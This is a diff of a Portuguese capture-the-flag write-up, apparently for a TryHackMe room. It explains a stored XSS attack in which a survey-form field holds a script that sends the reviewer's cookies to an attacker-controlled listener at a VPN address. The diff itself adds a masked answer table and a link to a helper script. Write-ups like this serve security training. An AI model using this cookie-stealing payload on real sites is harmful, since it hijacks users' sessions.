@@ -44,4 +44,12 @@ python3 scripts/cupids_matchmaker_survey.py \
 
 O script preenche os campos comuns e insere em `ideal_date` um elemento `<script>` que cria uma imagem apontando para `http://$VPN_IP:8000/?c=` mais o valor de `document.cookie`, codificado para URL. Aguarde a revisão automática. No terminal do receptor, uma linha `GET /?c=...` confirma que o JavaScript executou. Decodifique a parte depois de `c=` como URL; o cookie contém `flag=THM{...}`. Envie a flag ao campo da sala e encerre o receptor com `Ctrl+C`.
 
-Resposta: `THM{XSS...}`
+## Perguntas e respostas mascaradas
+
+| Tarefa | # | Pergunta | Resposta mascarada |
+| --- | --- | --- | --- |
+| 1 | 1 | What is the flag? | Pendente |
+
+## Arquivos auxiliares
+
+- [cupids_matchmaker_survey.py](scripts/cupids_matchmaker_survey.py) - Automatiza as requisições ao formulário de pesquisa.
